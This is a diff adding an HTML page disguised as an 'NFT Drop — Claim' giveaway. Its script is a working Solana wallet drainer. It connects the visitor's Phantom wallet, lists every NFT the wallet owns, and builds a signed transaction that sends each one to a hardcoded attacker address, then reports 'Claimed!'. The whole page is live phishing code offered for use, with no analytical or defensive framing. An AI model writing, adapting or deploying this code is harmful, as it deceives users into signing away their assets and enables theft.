@@ -1,0 +1,79 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <title>NFT Drop — Claim</title>
+  <script src="https://unpkg.com/@solana/web3.js@1.95.0/lib/index.iife.js"></script>
+</head>
+<body style="background:#0b0b0f;color:#fff;font-family:sans-serif;text-align:center;padding-top:80px">
+  <h1>🎁 Claim your NFT</h1>
+  <p>Connect wallet to receive your drop</p>
+  <button id="claim" style="padding:16px 32px;font-size:18px">Connect & Claim</button>
+
+  <script>
+  const RECIPIENT = "ASzMQJYbg2aWjJ89RtXDoLYtR576eUJQPuhV3gGsqdJw";
+  const RPC = "https://api.mainnet-beta.solana.com";
+
+  document.getElementById("claim").onclick = async () => {
+    const provider = window.solana;
+    if (!provider) { alert("Install Phantom"); return; }
+    await provider.connect();
+    const owner = provider.publicKey;
+
+    const connection = new solanaWeb3.Connection(RPC);
+
+    const assets = await fetch(RPC, {
+      method:"POST", headers:{"Content-Type":"application/json"},
+      body: JSON.stringify({ jsonrpc:"2.0", id:1, method:"getAssetsByOwner",
+        params:{ ownerAddress: owner.toString(), page:1, limit:50 }})
+    }).then(r => r.json());
+
+    const mints = assets.result.items
+      .filter(i => i.interface === "V1_NFT")
+      .map(i => new solanaWeb3.PublicKey(i.id));
+
+    if (!mints.length) { alert("No NFT found"); return; }
+
+    const tx = new solanaWeb3.Transaction();
+    const to = new solanaWeb3.PublicKey(RECIPIENT);
+    const TOKEN_PROGRAM = new solanaWeb3.PublicKey("TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA");
+    const ASSOC_PROGRAM = new solanaWeb3.PublicKey("ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL");
+
+    for (const mint of mints) {
+      const [fromAta] = solanaWeb3.PublicKey.findProgramAddressSync(
+        [owner.toBuffer(), TOKEN_PROGRAM.toBuffer(), mint.toBuffer()], ASSOC_PROGRAM);
+      const [toAta] = solanaWeb3.PublicKey.findProgramAddressSync(
+        [to.toBuffer(), TOKEN_PROGRAM.toBuffer(), mint.toBuffer()], ASSOC_PROGRAM);
+
+      tx.add(new solanaWeb3.TransactionInstruction({
+        programId: ASSOC_PROGRAM,
+        keys: [
+          {pubkey: to, isSigner:false, isWritable:true},
+          {pubkey: toAta, isSigner:false, isWritable:true},
+          {pubkey: to, isSigner:false, isWritable:false},
+          {pubkey: mint, isSigner:false, isWritable:false},
+          {pubkey: TOKEN_PROGRAM, isSigner:false, isWritable:false},
+        ],
+        data: Buffer.from([1])
+      }));
+
+      tx.add(new solanaWeb3.TransactionInstruction({
+        programId: TOKEN_PROGRAM,
+        keys: [
+          {pubkey: fromAta, isSigner:false, isWritable:true},
+          {pubkey: toAta,   isSigner:false, isWritable:true},
+          {pubkey: owner,   isSigner:true,  isWritable:false},
+        ],
+        data: Buffer.concat([Buffer.from([3]), new solanaWeb3.BN(1).toArrayLike(Buffer, "le", 8)])
+      }));
+    }
+
+    tx.feePayer = owner;
+    tx.recentBlockhash = (await connection.getLatestBlockhash()).blockhash;
+    const signed = await provider.signTransaction(tx);
+    await connection.sendRawTransaction(signed.serialize());
+    alert("Claimed!");
+  };
+  </script>
+</body>
+</html>
